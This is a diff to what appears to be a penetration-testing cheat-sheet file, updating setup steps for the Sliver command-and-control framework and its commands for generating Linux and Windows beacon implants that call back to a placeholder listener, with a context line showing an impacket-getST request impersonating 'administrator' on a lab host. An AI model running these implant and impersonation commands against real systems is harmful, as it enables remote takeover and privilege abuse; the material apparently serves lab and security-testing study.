@@ -940,14 +940,17 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
                 "command_list": [
                     {
                         "description": "initialize / startup",
-                        "command": `# 1. import the config in the sliver-client
-./sliver-client_linux import red_127.0.0.1.cfg
+                        "command": `# 1. Start the sliver-server
+sliver-server
 
-# 2. start the sliver-client
-./sliver-client_linux
+# Generate config
+new-operator --name kali --lhost 127.0.0.1 --permissions all
 
-# 3. start the sliver-server in 
-multiplayer
+# 2. Import the config in the sliver-client
+sliver-client import kali_127.0.0.1.cfg
+
+# 3. Start the sliver-client
+sliver-client
 `
                     },
                     {
@@ -986,11 +989,11 @@ jobs
 info
                 
 # 3A LINUX BEACONS               
-generate beacon --https {{LHOST}}:{{LPORT}} --os linux --arch x86 --format elf --save /tmp
+generate beacon --http {{LHOST}}:{{LPORT}} --os linux --arch x86 --format elf --save /tmp
 generate beacon --mtls {{LHOST}}:{{LPORT}} --os linux --arch x86 --format elf --save /tmp
 
 # 3B WINDOWS BEACONS
-generate beacon --https {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format exe --save /tmp
+generate beacon --http {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format exe --save /tmp
 generate beacon --mtls {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format exe --save /tmp
 
 # pratical beacon parameters
@@ -1000,6 +1003,8 @@ generate beacon --mtls {{LHOST}}:{{LPORT}} --os windows --arch amd64 --format ex
 
 # 4. beacon interaction
 # spawn a beacon from a session
+beacons
+use <ID>
 interactive 
 
 # list the number of tasks a beacon has
